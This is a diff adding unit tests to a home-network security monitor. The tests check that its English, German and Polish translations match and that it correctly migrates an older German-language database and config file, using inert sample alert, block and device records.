+  up INTEGER DEFAULT 0, down INTEGER DEFAULT 0, conns INTEGER DEFAULT 0, dns INTEGER DEFAULT 0,
+  PRIMARY KEY(device_id, minute, host, remote, port, dir)) WITHOUT ROWID;
+CREATE TABLE IF NOT EXISTS vorfall(id INTEGER PRIMARY KEY, notiz TEXT DEFAULT '', bewertung TEXT DEFAULT 'offen', geaendert REAL);
+CREATE TABLE IF NOT EXISTS beleg(device_id INTEGER, indicator TEXT, datei TEXT, pakete INTEGER, geaendert REAL,
+  PRIMARY KEY(device_id, indicator)) WITHOUT ROWID;
+CREATE TABLE IF NOT EXISTS abgefangen(day TEXT, device_id INTEGER, domain TEXT, n INTEGER, last REAL,
+  PRIMARY KEY(day, device_id, domain)) WITHOUT ROWID;
+CREATE TABLE IF NOT EXISTS setting(key TEXT PRIMARY KEY, value TEXT);
+CREATE TABLE IF NOT EXISTS audit(ts REAL, who TEXT, text TEXT);
+"""
+
+
+class Translations(unittest.TestCase):
+    """All three languages must have the same keys and the same placeholders."""
+
+    def test_catalogs_match(self):
+        import re
+        from cyberhomeguard import i18n
+        cats = {lang: i18n.catalog(lang) for lang in i18n.LANGS}
+        ph = lambda text: sorted(set(re.findall(r"\{(\w+)", text)))
+        for lang, cat in cats.items():
+            self.assertEqual(set(cat), set(cats["en"]), lang)
+            for k, v in cat.items():
+                self.assertEqual(ph(v), ph(cats["en"][k]), f"{lang} {k}")
+                self.assertTrue(v.strip(), f"{lang} {k} is empty")
+
+    def test_every_key_in_code_exists(self):
+        import glob
+        import os
+        import re
+        from cyberhomeguard import i18n, playbook, rules
+        cat = i18n.catalog("en")
+        root = os.path.dirname(rules.__file__)
+        used = set()
+        for path in glob.glob(root + "/**/*.py", recursive=True):
+            text = open(path, encoding="utf-8").read()
+            used |= set(re.findall(r'(?:msg|ref|Error|t\(\w+,|t\(lang,|self\.t)\(\s*"([a-z_]+\.[a-z_.0-9]+)"', text))
+            used |= set(re.findall(r'(?:msg|ref|PolicyError|ApiError)\("([a-z_]+\.[a-z_.0-9]+)"', text))
+        js = open(root + "/web/app.js", encoding="utf-8").read()
+        used |= set(re.findall(r'T\("((?:ui|type|finding|reason|answer|category|ev)\.[a-z_0-9]+)"', js))
+        for r in rules.RULES:
+            used |= {f"rule.{r}.title", f"rule.{r}.info", f"guide.{r}.meaning", f"guide.{r}.harmless", f"guide.{r}.step1"}
+        for c in playbook.COMMANDS:
+            used.add(f"cmd.{c}")
+        missing = sorted(k for k in used if k not in cat and not k.endswith(".") and k != "err.key")
+        self.assertEqual(missing, [])
+
+    def test_labels_and_formats(self):
+        from cyberhomeguard import i18n
+        self.assertEqual(i18n.label("~instead|HTTP|TLS", "de"), "HTTP statt TLS")
+        self.assertEqual(i18n.label("~connection|~adb", "en"), "Android remote debugging (ADB) connection")
+        self.assertEqual(i18n.human_bytes(1234567, "de"), "1,2 MB")
+        self.assertEqual(i18n.human_bytes(1234567, "en"), "1.2 MB")
+        self.assertEqual(i18n.number(1234567, "pl"), "1\u00a0234\u00a0567")
+        stored = i18n.msg("alert.upload", sent=5e8, previous=1e8)
+        self.assertEqual(i18n.render(stored, "en"), "Sent 500 MB this hour, previous maximum 100 MB.")
+        self.assertIn("500 MB", i18n.render(stored, "pl"))
+        self.assertEqual(i18n.render("alter deutscher Text", "en"), "alter deutscher Text")
+        self.assertEqual(i18n.t("xx", "rule.threat.title"), "Known threat")
+
+    def test_every_rule_has_guidance_in_every_language(self):
+        from cyberhomeguard import playbook, rules
+        for lang in ("en", "de", "pl"):
+            for r in rules.RULES:
+                g = playbook.render(r, {"ip": "1.2.3.4", "port": 1, "lport": 2, "name": "x", "device": "d"}, lang)
+                self.assertTrue(g["meaning"] and g["steps"], f"{lang} {r}")
+                self.assertFalse(any("{" in s for s in g["steps"]), f"{lang} {r}")
+
+
+class Migration(unittest.TestCase):
+    def old_db(self, path):
+        import sqlite3
+        db = sqlite3.connect(path)
+        db.executescript(OLD_SCHEMA)
+        db.execute("ALTER TABLE alert ADD COLUMN details TEXT DEFAULT '{}'")
+        db.execute("ALTER TABLE alert ADD COLUMN vorfall INTEGER")
+        db.execute("INSERT INTO device(id,key,mac,ip4,hostname,klasse,klasse_manuell,first_seen,last_seen,learn_until,streng,"
+                   "geschuetzt,stumm) VALUES(1,'02:00:00:00:01:0a','02:00:00:00:01:0a','192.168.178.10','DiskStation',"
+                   "'kamera',1,1,2,3,1,0,1)")
+        db.execute("INSERT INTO device(id,key,name,klasse,first_seen,last_seen,learn_until) "
+                   "VALUES(2,'v6:unbekannt','IPv6 ohne Zuordnung','unbekannt',1,2,3)")
+        db.execute("INSERT INTO target VALUES(20000,1,'eingehend · Port 5001',1,2,3,0,0)")
+        db.execute("INSERT INTO baseline VALUES(1,'example.org',1,0)")
+        details = json.dumps({"ereignisse": [{"art": "verbindung", "zeit": 5, "richtung": "ein", "sicher": True,
+                                              "grund": "Verbindungsaufbau gesehen", "gegenstelle": "45.148.10.122",
+                                              "port_aussen": 50000, "port_innen": 5001, "antwort": "angenommen"}],
+                              "liste": "Spamhaus DROP"})
+        db.execute("INSERT INTO alert(id,ts,last_ts,count,rule,level,device_id,domain,text,state,note,mailed,details,vorfall) "
+                   "VALUES(7,1,2,3,'verdaechtige_ip','warnung',1,'Port 5001','Alter Text','neu','',1,?,7)", (details,))
+        db.execute("INSERT INTO block VALUES(1,1,NULL,1,NULL,'fritzbox','192.168.178.10','automatisch','Alarm 7','aktiv','')")
+        db.execute("INSERT INTO insight VALUES(1,'x.example','schadmuster','Krypto-Mining',1,2,1)")
+        db.execute("INSERT INTO rhythm VALUES(1,'x.example',60,2)")
+        db.execute("INSERT INTO verlauf VALUES(100,1,'eingehend · Port 5001','45.148.10.122',5001,6,'ein',1,2,1,0)")
+        db.execute("INSERT INTO vorfall VALUES(7,'war ich','harmlos',3)")
+        db.execute("INSERT INTO beleg VALUES(1,'45.148.10.122','1-abc.pcap',3,4)")
+        db.execute("INSERT INTO abgefangen VALUES('2026-12-18',1,'evil.example',4,5)")
+        db.execute("INSERT INTO audit VALUES(1,'Oberfläche','Gesperrt: DiskStation (ganzes Gerät)')")
+        for k, v in (("modus", "action"), ("passwort", "salt$hash"), ("installiert", 1),
+                     ("regeln", {"takt": {"aktiv": False}, "tracker": {"aktion": "sperren", "mail": True}}),
+                     ("werte", {"klassen": ["tv", "kamera"], "gesperrte_melden": True, "ziele_max": 99}),
+                     ("sitzungen", {"x": 1}), ("ausnahmen", ["a.example"])):
+            db.execute("INSERT INTO setting VALUES(?,?)", (k, json.dumps(v)))
+        db.commit()
+        db.close()
+
+    def test_database(self):
+        import os
+        from cyberhomeguard import migrate
+        from cyberhomeguard.store import Store
+        d = tempfile.mkdtemp()
+        self.old_db(d + "/old.db")
+        self.assertEqual(migrate.convert_db(d + "/old.db", d + "/new.db"), 1)
+        with self.assertRaises(FileExistsError):
+            migrate.convert_db(d + "/old.db", d + "/new.db")
+        s = Store(d + "/new.db")
+        dev = s.one("SELECT * FROM device WHERE id=1")
+        self.assertEqual((dev["category"], dev["category_manual"], dev["strict"], dev["muted"]), ("camera", 1, 1, 1))
+        self.assertEqual(s.one("SELECT key, name, category FROM device WHERE id=2"),
+                         {"key": "v6:unknown", "name": "IPv6", "category": "unknown"})
+        a = s.one("SELECT * FROM alert")
+        self.assertEqual((a["rule"], a["level"], a["state"], a["incident"], a["text"]),
+                         ("suspicious_ip", "warning", "new", 7, "Alter Text"))
+        ev = json.loads(a["details"])
+        self.assertEqual(ev["list"], "Spamhaus DROP")
+        self.assertEqual({k: ev["events"][0][k] for k in ("kind", "direction", "reason", "remote", "local_port", "answer")},
+                         {"kind": "connection", "direction": "in", "reason": "syn", "remote": "45.148.10.122",
+                          "local_port": 5001, "answer": "accepted"})
+        self.assertEqual(s.one("SELECT origin, state FROM block"), {"origin": "auto", "state": "active"})
+        self.assertEqual(s.one("SELECT kind FROM insight")["kind"], "malware")
+        self.assertEqual(s.one("SELECT host, dir FROM history"), {"host": "~inbound|5001", "dir": "in"})
+        self.assertEqual(s.one("SELECT host FROM target")["host"], "~inbound|5001")
+        self.assertEqual(s.one("SELECT note, rating FROM incident"), {"note": "war ich", "rating": "harmless"})
+        self.assertEqual(s.one("SELECT file FROM evidence")["file"], "1-abc.pcap")
+        self.assertEqual(s.one("SELECT n FROM blocked_hit")["n"], 4)
+        self.assertEqual(s.one("SELECT who FROM audit")["who"], "ui")
+        self.assertEqual(s.get("mode"), "action")
+        self.assertEqual(s.get("password"), "salt$hash")
+        self.assertEqual(s.get("rules"), {"beacon": {"enabled": False}, "tracker": {"action": "block", "mail": True}})
+        self.assertEqual(s.get("values"), {"categories": ["tv", "camera"], "report_blocked": True, "max_targets": 99})
+        self.assertEqual(s.get("exceptions"), ["a.example"])
+        app = make()
+        app.store = s
+        from cyberhomeguard.web import Api
+        api = Api(app)
+        api.lang = "en"
+        inc = api.get_incident({"id": 7})
+        self.assertEqual(inc["alerts"][0]["title"], "Suspicious IP")
+        self.assertEqual(inc["rating"], "harmless")
+        os.remove(d + "/old.db")
+
+    def test_config(self):
+        import os
+        from cyberhomeguard import migrate
+        d = tempfile.mkdtemp()
+        with open(d + "/old.toml", "w") as f:
+            f.write(f'[allgemein]\ndaten = "{d}/data"\nbericht = "taeglich"\nlern_tage = 7\n[web]\nadresse = "http://x:8090"\n'
+                    '[modul.fritzbox]\nhost = "192.168.178.1"\nbenutzer = "hw"\npasswort = "geheim"\n'
+                    'schnittstelle = "1-lan"\npaketlaenge = 1600\n'
+                    '[modul.mail]\nserver = "m"\nvon = "a@b"\nan = ["c@d"]\nverschluesselung = "keine"\n'
+                    '[modul.bedrohungen]\nnetzbetreiber = false\nthreatfox_schluessel = "k"\n'
+                    '[modul.adguard]\nurl = "http://h:3080"\nintervall_s = 5\n')
+        with self.assertRaisesRegex(config.ConfigError, "migrate"):
+            config.load(d + "/old.toml")
+        self.assertEqual(migrate.run(d + "/old.toml", d + "/new.toml", out=lambda *_: None), 0)
+        self.assertEqual(oct(os.stat(d + "/new.toml").st_mode & 0o777), "0o640")
+        cfg = config.load(d + "/new.toml")
+        self.assertEqual((cfg["general"]["report"], cfg["general"]["learn_days"], cfg["general"]["language"]),
+                         ("daily", 7, "de"))
+        self.assertEqual(cfg["web"]["address"], "http://x:8090")
+        fb = cfg["module"]["fritzbox"]
+        self.assertEqual((fb["user"], fb["password"], fb["interface"], fb["snaplen"]), ("hw", "geheim", "1-lan", 1600))
+        mail = cfg["module"]["mail"]
+        self.assertEqual((mail["from"], mail["to"], mail["encryption"]), ("a@b", ["c@d"], "none"))
+        self.assertEqual(cfg["module"]["threats"], {"asn": False, "threatfox_key": "k"})
+        self.assertEqual(cfg["general"]["data_dir"], d + "/data")
+        self.assertEqual(cfg["module"]["adguard"]["interval_s"], 5)
+        self.assertEqual(migrate.run(d + "/old.toml", d + "/new.toml", out=lambda *_: None), 1)  # never overwrites
